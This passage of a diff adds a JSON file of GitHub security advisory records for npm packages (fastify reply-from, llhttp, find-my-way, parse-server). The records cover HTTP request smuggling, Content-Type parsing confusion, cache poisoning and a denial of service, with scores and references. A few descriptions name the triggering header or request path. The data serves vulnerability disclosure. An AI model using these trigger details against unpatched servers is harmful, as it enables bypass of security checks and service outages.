+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+        "score": 9.8
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "hackermondev",
+          "id": 60828015,
+          "node_id": "MDQ6VXNlcjYwODI4MDE1",
+          "avatar_url": "https://avatars.githubusercontent.com/u/60828015?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/hackermondev",
+          "html_url": "https://github.com/hackermondev",
+          "followers_url": "https://api.github.com/users/hackermondev/followers",
+          "following_url": "https://api.github.com/users/hackermondev/following{/other_user}",
+          "gists_url": "https://api.github.com/users/hackermondev/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/hackermondev/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/hackermondev/subscriptions",
+          "organizations_url": "https://api.github.com/users/hackermondev/orgs",
+          "repos_url": "https://api.github.com/users/hackermondev/repos",
+          "events_url": "https://api.github.com/users/hackermondev/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/hackermondev/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "finder"
+      }
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+      "score": 9.8
+    },
+    "epss": {
+      "percentage": 0.00823,
+      "percentile": 0.57524
+    }
+  },
+  {
+    "ghsa_id": "GHSA-v2v2-hph8-q5xp",
+    "cve_id": "CVE-2023-51701",
+    "url": "https://api.github.com/advisories/GHSA-v2v2-hph8-q5xp",
+    "html_url": "https://github.com/advisories/GHSA-v2v2-hph8-q5xp",
+    "summary": "@fastify/reply-from JSON Content-Type parsing confusion",
+    "description": "### Impact\n\nThe main repo of fastify use [fast-content-type-parse](https://github.com/fastify/fast-content-type-parse) to parse request Content-Type, which will [trim after split](https://github.com/fastify/fast-content-type-parse/blob/2776d054dd48e9ce40b8d5e5ff9b46fee82b95f1/index.js#L59).\n\nThe [fastify-reply-from](https://github.com/fastify/fastify-reply-from/blob/b79a22d6eb9a0b52cfbe8eb2cb22ad65f5a39e64/index.js#L118C14-L118C14) have not use this repo to unify the parse of Content-Type, which [won't trim](https://github.com/fastify/fastify-reply-from/blob/b79a22d6eb9a0b52cfbe8eb2cb22ad65f5a39e64/index.js#L118C14-L118C14).\n\nAs a result, a reverse proxy server built with `@fastify/reply-from` could misinterpret the incoming body by passing an header `ContentType: application/json ; charset=utf-8`. This can lead to bypass of security checks.\n\n### Patches\n\n`@fastify/reply-from` v9.6.0 include the fix. \n\n### Workarounds\n\nThere are no known workarounds.\n\n### References\n\nHackerone Report: https://hackerone.com/reports/2295770.",
+    "type": "reviewed",
+    "severity": "medium",
+    "repository_advisory_url": "https://api.github.com/repos/fastify/fastify-reply-from/security-advisories/GHSA-v2v2-hph8-q5xp",
+    "source_code_location": "https://github.com/fastify/fastify-reply-from",
+    "identifiers": [
+      {
+        "value": "GHSA-v2v2-hph8-q5xp",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2023-51701",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/fastify/fastify-reply-from/security/advisories/GHSA-v2v2-hph8-q5xp",
+      "https://github.com/fastify/fastify-reply-from/commit/cbd7c17c09e6476268e34f5e499a6b923e8acc18",
+      "https://github.com/fastify/fastify-reply-from/releases/tag/v9.6.0",
+      "https://nvd.nist.gov/vuln/detail/CVE-2023-51701",
+      "https://github.com/advisories/GHSA-v2v2-hph8-q5xp"
+    ],
+    "published_at": "2024-01-08T15:22:40Z",
+    "updated_at": "2024-01-08T16:47:58Z",
+    "github_reviewed_at": "2024-01-08T15:22:40Z",
+    "nvd_published_at": "2024-01-08T14:15:46Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "@fastify/reply-from"
+        },
+        "vulnerable_version_range": "< 9.6.0",
+        "first_patched_version": "9.6.0",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+        "score": 5.3
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "qwerty472123",
+          "id": 5781325,
+          "node_id": "MDQ6VXNlcjU3ODEzMjU=",
+          "avatar_url": "https://avatars.githubusercontent.com/u/5781325?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/qwerty472123",
+          "html_url": "https://github.com/qwerty472123",
+          "followers_url": "https://api.github.com/users/qwerty472123/followers",
+          "following_url": "https://api.github.com/users/qwerty472123/following{/other_user}",
+          "gists_url": "https://api.github.com/users/qwerty472123/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/qwerty472123/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/qwerty472123/subscriptions",
+          "organizations_url": "https://api.github.com/users/qwerty472123/orgs",
+          "repos_url": "https://api.github.com/users/qwerty472123/repos",
+          "events_url": "https://api.github.com/users/qwerty472123/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/qwerty472123/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "reporter"
+      }
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+      "score": 5.3
+    },
+    "epss": {
+      "percentage": 0.00479,
+      "percentile": 0.41512
+    }
+  },
+  {
+    "ghsa_id": "GHSA-q5vx-44v4-gch4",
+    "cve_id": "CVE-2022-32214",
+    "url": "https://api.github.com/advisories/GHSA-q5vx-44v4-gch4",
+    "html_url": "https://github.com/advisories/GHSA-q5vx-44v4-gch4",
+    "summary": "llhttp allows HTTP Request Smuggling via Improper Delimiting of Header Fields",
+    "description": "The llhttp parser in the http module in Node.js does not strictly use the CRLF sequence to delimit HTTP requests. The LF character (without CR) is sufficient to delimit HTTP header fields in the lihttp parser. According to RFC7230 section 3, only the CRLF sequence should delimit each header-field. This can lead to HTTP Request Smuggling (HRS).",
+    "type": "reviewed",
+    "severity": "critical",
+    "repository_advisory_url": null,
+    "source_code_location": "",
+    "identifiers": [
+      {
+        "value": "GHSA-q5vx-44v4-gch4",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2022-32214",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://nvd.nist.gov/vuln/detail/CVE-2022-32214",
+      "https://hackerone.com/reports/1524692",
+      "https://nodejs.org/en/blog/vulnerability/july-2022-security-releases/",
+      "https://security.netapp.com/advisory/ntap-20220915-0001/",
+      "https://www.debian.org/security/2023/dsa-5326",
+      "https://github.com/nodejs/llhttp/commit/18a4afc7ffb4e49dc9e2daebc50588199a6d1dbb",
+      "https://datatracker.ietf.org/doc/html/rfc7230#section-3",
+      "https://github.com/advisories/GHSA-q5vx-44v4-gch4"
+    ],
+    "published_at": "2022-07-15T00:00:18Z",
+    "updated_at": "2023-07-11T00:18:18Z",
+    "github_reviewed_at": "2023-07-11T00:18:17Z",
+    "nvd_published_at": "2022-07-14T15:15:00Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "llhttp"
+        },
+        "vulnerable_version_range": "< 6.0.7",
+        "first_patched_version": "6.0.7",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+        "score": 9.1
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+
+    ],
+    "comments": 0,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+      "score": 9.1
+    },
+    "epss": {
+      "percentage": 0.81832,
+      "percentile": 0.99638
+    }
+  },
+  {
+    "ghsa_id": "GHSA-5689-v88g-g6rv",
+    "cve_id": "CVE-2022-32213",
+    "url": "https://api.github.com/advisories/GHSA-5689-v88g-g6rv",
+    "html_url": "https://github.com/advisories/GHSA-5689-v88g-g6rv",
+    "summary": "llhttp allows HTTP Request Smuggling via Flawed Parsing of Transfer-Encoding",
+    "description": "The llhttp parser in the http module in Node.js v17.x does not correctly parse and validate Transfer-Encoding headers and can lead to HTTP Request Smuggling (HRS).\n\nImpacts:\n\n- All versions of the nodejs 18.x, 16.x, and 14.x releases lines.\n- llhttp v6.0.7 and llhttp v2.1.5 contains the fixes that were updated inside Node.js",
+    "type": "reviewed",
+    "severity": "critical",
+    "repository_advisory_url": null,
+    "source_code_location": "",
+    "identifiers": [
+      {
+        "value": "GHSA-5689-v88g-g6rv",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2022-32213",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://nvd.nist.gov/vuln/detail/CVE-2022-32213",
+      "https://nodejs.org/en/blog/vulnerability/july-2022-security-releases/",
+      "https://security.netapp.com/advisory/ntap-20220915-0001/",
+      "https://hackerone.com/reports/1524555",
+      "https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/2ICG6CSIB3GUWH5DUSQEVX53MOJW7LYK/",
+      "https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/QCNN3YG2BCLS4ZEKJ3CLSUT6AS7AXTH3/",
+      "https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/VMQK5L5SBYD47QQZ67LEMHNQ662GH3OY/",
+      "https://cert-portal.siemens.com/productcert/pdf/ssa-332410.pdf",
+      "https://www.debian.org/security/2023/dsa-5326",
+      "https://github.com/nodejs/llhttp/commit/18a4afc7ffb4e49dc9e2daebc50588199a6d1dbb",
+      "https://github.com/advisories/GHSA-5689-v88g-g6rv"
+    ],
+    "published_at": "2022-07-15T00:00:18Z",
+    "updated_at": "2023-07-10T21:31:53Z",
+    "github_reviewed_at": "2023-07-10T21:31:51Z",
+    "nvd_published_at": "2022-07-14T15:15:00Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "llhttp"
+        },
+        "vulnerable_version_range": "< 6.0.7",
+        "first_patched_version": "6.0.7",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+        "score": 9.1
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+
+    ],
+    "comments": 0,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+      "score": 9.1
+    },
+    "epss": {
+      "percentage": 0.44843,
+      "percentile": 0.98766
+    }
+  },
+  {
+    "ghsa_id": "GHSA-jgrh-5m3h-9c5f",
+    "cve_id": "CVE-2020-7764",
+    "url": "https://api.github.com/advisories/GHSA-jgrh-5m3h-9c5f",
+    "html_url": "https://github.com/advisories/GHSA-jgrh-5m3h-9c5f",
+    "summary": "Web Cache Poisoning in find-my-way",
+    "description": "This affects the package find-my-way before 2.2.5, from 3.0.0 and before 3.0.5. It accepts the Accept-Version' header by default, and if versioned routes are not being used, this could lead to a denial of service. Accept-Version can be used as an unkeyed header in a cache poisoning attack.",
+    "type": "reviewed",
+    "severity": "medium",
+    "repository_advisory_url": null,
+    "source_code_location": "",
+    "identifiers": [
+      {
+        "value": "GHSA-jgrh-5m3h-9c5f",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2020-7764",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://nvd.nist.gov/vuln/detail/CVE-2020-7764",
+      "https://github.com/delvedor/find-my-way/commit/ab408354690e6b9cf3c4724befb3b3fa4bb90aac",
+      "https://snyk.io/vuln/SNYK-JS-FINDMYWAY-1038269",
+      "https://www.npmjs.com/package/find-my-way",
+      "https://github.com/advisories/GHSA-jgrh-5m3h-9c5f"
+    ],
+    "published_at": "2020-11-09T22:17:13Z",
+    "updated_at": "2023-01-09T05:04:07Z",
+    "github_reviewed_at": "2020-11-09T22:16:44Z",
+    "nvd_published_at": null,
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "find-my-way"
+        },
+        "vulnerable_version_range": "< 2.2.5",
+        "first_patched_version": "2.2.5",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "find-my-way"
+        },
+        "vulnerable_version_range": ">= 3.0.0, < 3.0.5",
+        "first_patched_version": "3.0.5",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H",
+        "score": 5.9
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+
+    ],
+    "comments": 0,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H",
+      "score": 5.9
+    },
+    "epss": {
+      "percentage": 0.01777,
+      "percentile": 0.78504
+    }
+  },
+  {
+    "ghsa_id": "GHSA-2479-qvv7-47qq",
+    "cve_id": "CVE-2019-1020012",
+    "url": "https://api.github.com/advisories/GHSA-2479-qvv7-47qq",
+    "html_url": "https://github.com/advisories/GHSA-2479-qvv7-47qq",
+    "summary": "Parse Server before v3.4.1 vulnerable to Denial of Service",
+    "description": "### Impact\n\nIf a POST request is made to /parse/classes/_Audience (or other volatile class), any subsuquent POST requests result in an internal server error (500).\n\n\n### Patches\nAfflicted installations will also have to remove the offending collection from their database.\n\nYes, patched in 3.4.1\n\n### Workarounds\n\nYes, user can apply: https://github.com/parse-community/parse-server/commit/8709daf698ea69b59268cb66f0f7cee75b52daa5\n\n### References\nNothing other than this advisory at this time\n\n### For more information\nIf you have any questions or comments about this advisory:\n* Open an issue in [parse-server](https://github.com/parse-community/parse-server)\n* Email us at [security@parseplatform.org](mailto:security@parseplatform.org)\n",
+    "type": "reviewed",
+    "severity": "high",
+    "repository_advisory_url": "https://api.github.com/repos/parse-community/parse-server/security-advisories/GHSA-2479-qvv7-47qq",
+    "source_code_location": "https://github.com/parse-community/parse-server",
+    "identifiers": [
+      {
+        "value": "GHSA-2479-qvv7-47qq",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2019-1020012",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/parse-community/parse-server/security/advisories/GHSA-2479-qvv7-47qq",
+      "https://nvd.nist.gov/vuln/detail/CVE-2019-1020012",
+      "https://github.com/advisories/GHSA-2479-qvv7-47qq",
+      "https://snyk.io/vuln/SNYK-JS-PARSESERVER-455635",
+      "https://www.npmjs.com/advisories/1113"
+    ],
+    "published_at": "2019-06-13T16:22:13Z",
+    "updated_at": "2023-01-08T05:03:02Z",
+    "github_reviewed_at": "2020-06-16T20:51:19Z",
+    "nvd_published_at": null,
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "parse-server"
+        },
+        "vulnerable_version_range": "< 3.4.1",
+        "first_patched_version": "3.4.1",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+        "score": 7.5
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+
+    ],
+    "comments": 13,
+    "cvss": {
+      "vector_string": "CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+      "score": 7.5
+    },
+    "epss": {
+      "percentage": 0.01399,
+      "percentile": 0.72508
+    }
+  }
+]
